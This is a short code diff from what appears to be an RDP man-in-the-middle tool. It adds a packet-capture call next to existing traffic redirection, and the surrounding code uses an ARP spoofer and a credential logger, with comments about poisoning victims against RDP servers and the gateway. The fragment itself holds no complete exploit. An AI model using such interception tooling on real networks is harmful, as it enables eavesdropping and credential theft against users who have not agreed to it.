@@ -35,7 +35,7 @@ import threading
 from .. import certreq
 from ..certs import CertStore, upstream_context
 from ..logging_utils import cred, log
-from ..net import (ARPSpoofer, Shutdown, enable_redirects, exclude_targets, expand_targets,
+from ..net import (ARPSpoofer, Shutdown, enable_redirects, start_capture, exclude_targets, expand_targets,
                    is_ipv6, open_listeners, original_dst, start_accept_loops)
 
 # RDP negotiation (MS-RDPBCGR) - protocol bitmask
@@ -526,6 +526,7 @@ def run(args):
     shutdown = Shutdown()
     spoofer = None
     enable_redirects(args, shutdown, [port], port, servers)
+    start_capture(args, shutdown, [port])
     if not (args.no_arp or args.no_spoofing):
         # poison the victims AGAINST the RDP servers (direct intra-subnet traffic)
         # AND the gateway (servers outside the subnet).
